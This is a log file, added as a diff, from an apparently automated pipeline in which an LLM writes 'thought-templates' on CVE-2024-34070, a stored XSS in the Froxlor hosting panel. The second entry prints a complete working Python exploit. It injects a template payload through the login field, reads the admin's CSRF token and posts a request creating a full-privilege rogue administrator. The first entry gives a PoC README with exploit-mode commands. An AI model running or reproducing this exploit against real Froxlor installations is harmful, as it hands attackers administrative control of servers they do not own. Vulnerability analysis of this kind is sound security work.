@@ -1,0 +1,229 @@
+2026-08-10 18:03:12,374 - INFO     - Requesting LLM to distill thought-template...
+2026-08-10 18:03:15,983 - INFO     - Distilled thought-template:
+### Vulnerability Class: Stored Cross-Site Scripting (XSS) in Froxlor < 2.1.9 (CVE-2024-34070, CWE-79)
+
+**Core Principle / Root Cause**: The fundamental weakness lies in the improper neutralization of user-supplied data (specifically, failed login attempts containing malicious input) before writing it to the system log and subsequently rendering it within an administrative context. When an administrator or automation bot views the system logs, the untrusted input is executed in the context of their browser session.
+
+**Attack Pattern / Methodology**:
+- **Payload Vector**: Malicious JavaScript payloads injected into input fields (such as login parameters) that naturally get recorded into the system logs upon failure.
+- **Trigger Mechanism**: Exploits the administrative logging interface. When an administrator views the system logs containing the failed login entries, the stored XSS payload executes.
+- **Privilege Escalation Objective**: The payload leverages the victim administrator's active session to perform unauthorized actions, such as dynamically creating a new administrator account with custom credentials.
+
+**Detection / Verification Strategy**:
+- **Version Fingerprinting**: Send HTTP requests to identify the Froxlor instance and optionally authenticate with valid credentials to extract and verify whether the running version is strictly `< 2.1.9`.
+- **Behavioral Verification**: Ingest and test login endpoints with payload strings to confirm if logging mechanisms store input without adequate sanitization, followed by verifying whether a newly created administrator account can successfully authenticate.
+
+**Concrete Example Analysis**:
+The following scripts illustrate the implementation and entry point for detecting and exploiting CVE-2024-34070.
+
+**File: `README.md`**
+```markdown
+# CVE-2024-34070 Froxlor PoC
+
+Python proof of concept for CVE-2024-34070, a stored XSS issue in Froxlor before 2.1.9 through failed login attempts written to the system log.
+
+## WARNING
+
+This project is for authorized security testing, CTF labs, and educational use only. Do not run this against systems you do not own or do not have explicit permission to test. The exploit mode can create an administrator account on the target Froxlor instance.
+
+## Features
+
+- Detect a Froxlor instance.
+- Extract the Froxlor version from an authenticated admin session, when valid credentials are provided.
+- Report whether the detected version is vulnerable (`< 2.1.9`).
+- Inject the stored XSS payload that creates a new administrator.
+- Verify whether the created administrator account can log in.
+
+## Usage
+
+Unauthenticated detection:
+
+```bash
+python3 main.py --url http://240.0.0.1:8080 --check
+```
+
+Authenticated detection, used to retrieve the exact Froxlor version:
+
+```bash
+python3 main.py --url http://240.0.0.1:8080 --check --login admin --password 'password'
+```
+
+Exploit mode, creating a new administrator:
+
+```bash
+python3 main.py --url http://240.0.0.1:8080 --exploit \
+  --new-admin abcd \
+  --new-password 'Abcd@@1234' \
+  --new-email yldrmtest@gmail.com
+```
+
+If an administrator or automation bot reads the Froxlor system logs, the verification step should eventually redirect to `admin_index.php`.
+
+## Notes
+
+- The script uses only the Python standard library.
+- Without an authenticated admin session, the exact version may be unknown. In that case, `--check` can confirm Froxlor but cannot strictly determine vulnerability.
+- The payload uses a relative URL (`/admin_admins.php`) so it works against the target instance instead of a hard-coded domain.
+```
+
+**File: `main.py`**
+```python
+#!/usr/bin/env python3
+from cve_2024_34070.cli import main
+
+
+if __name__ == "__main__":
+    raise SystemExit(main())
+```
+
+*Explanation of the Example*: The PoC provides an interface to target vulnerable Froxlor instances. By interfacing with the login and logging mechanisms, it demonstrates how an unescaped input vector gets preserved in system logs, allowing execution when viewed by an administrative user to automate privileged tasks (such as account creation).
+2026-08-10 18:03:15,986 - INFO     - Requesting LLM to distill thought-template...
+2026-08-10 18:03:22,967 - INFO     - Distilled thought-template:
+### Vulnerability Class: Cross-Site Scripting (XSS) / Template Injection leading to Privilege Escalation in Froxlor (CVE-2024-34070, CWE-79)
+
+**Core Principle / Root Cause**: The root cause of the vulnerability lies in the improper sanitization and handling of user-supplied input (specifically within the `loginname` parameter) before it is processed, reflected, or evaluated by a templating engine or frontend component. This allows an attacker to inject arbitrary JavaScript payloads that execute in the context of an administrator's browser session, bypassing intended security controls to perform unauthorized state-changing actions (such as creating a new administrator account).
+
+**Attack Pattern / Methodology**:
+- **Payload Structure**: The exploit takes advantage of template injection or XSS syntax embedded directly inside the login form fields (specifically `loginname`). It uses JavaScript template literals or constructor execution blocks (`{{$emit.constructor`...`) to dynamically execute arbitrary JavaScript code.
+- **CSRF Token Extraction**: The injected JavaScript dynamically queries the DOM of the authenticated admin interface to extract the Anti-CSRF token (`csrf-token` meta tag) required to submit valid requests.
+- **Privilege Escalation Request**: Using the harvested CSRF token, the script constructs an asynchronous XMLHttpRequest (`XHR`) to `admin_admins.php` with parameters configured to add a new rogue administrator user with full privileges.
+- **HTTP Endpoint**: The primary vector targets the authentication endpoint where the vulnerable parameter (`loginname`) is processed via HTTP POST requests (`Content-Type: application/x-www-form-urlencoded`).
+
+**Detection / Verification Strategy**:
+1. Check the target application version to see if it falls under the vulnerable range for CVE-2024-34070.
+2. Send a crafted POST request to the authentication endpoint with a specially formatted payload injected into the `loginname` field.
+3. Verify if the payload is improperly handled/reflected, or monitor for secondary actions (such as the creation of a rogue administrative account or polling the application via login attempts to confirm successful execution).
+
+**Concrete Example Analysis**:
+The provided Python script exemplifies the full exploitation chain for CVE-2024-34070. It automatically formats the payload, checks for pre-existing account collisions, transmits the malicious payload to the target server, and provides an option to continuously poll the login interface to verify if the rogue account has been successfully created.
+
+```python
+# ===== File: CVE.py =====
+from urllib.parse import quote, unquote
+import requests
+from bs4 import BeautifulSoup
+import time 
+from colorama import init, Fore, Style
+
+session = requests.Session()
+
+headers = {
+    'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64)',
+    'Content-Type': 'application/x-www-form-urlencoded'
+}
+
+# === Utility Print Functions ===
+def print_status(msg: str) -> None:
+    """Print status message in cyan."""
+    print(Fore.CYAN + "[*] " + msg + Fore.WHITE)
+
+def print_good(msg: str) -> None:
+    """Print success message in green."""
+    print(Fore.GREEN + "[+] " + msg + Fore.WHITE )
+
+def print_warn(msg: str) -> None:
+    """Print warning message in yellow."""
+    print(Fore.YELLOW + "[!] " + msg + Fore.WHITE)
+
+def print_fail(msg: str) -> None:
+    """Print failure message in red."""
+    print(Fore.RED + "[-] " + msg + Fore.WHITE)
+
+def print_title(msg: str) -> None:
+    """Print a formatted title in magenta."""
+    print(Fore.MAGENTA + f"\n=== {msg} ===\n" + Fore.WHITE)
+
+# Send payload and return code number + redirection
+def send_payload(server , payload): 
+    try : 
+        response = session.post(server, headers=headers, data=payload, allow_redirects=False)
+    except Exception as e:
+        print_warn(f"Erreur while sending a payload : {e}") 
+        return "error", e
+    return response.status_code, response.headers.get("Location")
+
+def check_account_exist(server, username, password): 
+    payload = f'''loginname={username}&password={password}&dologin='''
+    code , place = send_payload(server,payload)
+    if place != "index.php?showmessage=2" : 
+        print_status("Username and password already match to a account.")
+        choise=""
+        while choise not in ["yes", "no"]:
+            choise = input("Do you still want to make the exploit with this credentials : ").strip().lower()
+        if choise == "no":
+            print_good("End of the script")
+            exit(0)
+    else : 
+        print_status("Username don't match with the password. The exploit is starting...")
+
+def looping_log(server,username,password):
+    print_title("Checking the succes of the exploit")
+    payload = f'''loginname={username}&password={password}&dologin='''
+    print_status("Trying to connect every 10 secondes")
+    while 1: 
+        try :
+            response = session.post(server, headers=headers, data=payload, allow_redirects=False)
+        except Exception as e:
+            print_warn(f"Connection error during exploit verification : {e}")
+        if response.status_code == 302 and response.headers.get("Location") == "admin_index.php":
+            print_good(f"Exploit worked, you have now a count on {server} at '{unquote(username)}':'{unquote(password)}'")
+            exit(0)
+        else :
+            time.sleep(10)
+        
+
+
+def exploit(server,username,password): 
+    username_encoded = quote(username)
+    password_encoded = quote(password)
+    server_encoded = quote(server)
+    payload =f'''loginname={username_encoded}{{{{$emit.constructor`function+b(){{var+metaTag%3ddocument.querySelector('meta[name%3d"csrf-token"]')\
+%3bvar+csrfToken%3dmetaTag.getAttribute('content')%3bvar+xhr%3dnew+XMLHttpRequest()\
+%3bvar+url%3d"{server_encoded}/admin_admins.php"%3bvar+params%3d"new_loginname%3d{username_encoded}%26\
+admin_password%3d{password_encoded}%26admin_password_suggestion%3dmgphdKecOu%26def_language%3den%26\
+api_allowed%3d0%26api_allowed%3d1%26name%3dAbcd%26email%3dyldrmtest%40gmail.com%26custom_notes%3d%26custom_notes_show\
+%3d0%26ipaddress%3d-1%26change_serversettings%3d0%26change_serversettings%3d1%26customers%3d0%26customers_ul%3d1%26customers_see_all\
+%3d0%26customers_see_all%3d1%26domains%3d0%26domains_ul%3d1%26caneditphpsettings%3d0%26caneditphpsettings%3d1%26\
+diskspace%3d0%26diskspace_ul%3d1%26traffic%3d0%26traffic_ul%3d1%26subdomains%3d0%26subdomains_ul%3d1%26emails%3d0%26emails_ul%3d1%26\
+email_accounts%3d0%26email_accounts_ul%3d1%26email_forwarders%3d0%26email_forwarders_ul%3d1%26ftps%3d0%26ftps_ul%3d1%26mysqls%3d0%26\
+mysqls_ul%3d1%26csrf_token%3d"%2bcsrfToken%2b"%26page%3dadmins%26action%3dadd%26send%3dsend"%3bxhr.open("POST",url,true)%3bxhr.setRequestHeader\
+("Content-type","application/x-www-form-urlencoded")%3bxhr.send(params)}}\
+%3ba%3db()`()}}}}&password={password_encoded}&dologin='''
+    
+    # Check if the account already exist
+    check_account_exist(server, username_encoded, password_encoded)
+
+    # Send payload
+    code , place = send_payload(server,payload)
+
+    # If error during the process
+    if code == "error": 
+        print_fail(f"Error sending XSS file : {place}")
+        print_fail(f"End of the exploit")
+        exit(1)
+    # If redirect on bad credentials    
+    elif code == 302 and place == "index.php?showmessage=2":
+        print_good("XSS correctly transmitted")
+        choise = ""
+        while choise not in ["yes", "no"]:
+            choise = input("Try login every 10 secondes (noisy) : ").strip().lower()
+        if choise == "yes":
+            looping_log(server, username_encoded, password_encoded)
+        else : 
+            print_good("End of the exploit")
+    # Don't process the rest
+    else :
+        print_warn("Response don't take in charge by the exploit.")
+        print_warn(f"Response status : {code}, redirection : {place}")
+        exit(1)
+    
+def main(): 
+    print_title("🔎 Script for CVE-2024-34070 by Akira07210. Credit to froxlor for the vuln discover.")
+    target = input("Target url : ")
+    username = input("Username : ")
+    password = input("Password : ")
+    print_title(" 💀 Starting the exploit")
+    exploit(target,username,password)
+
+main()
+```
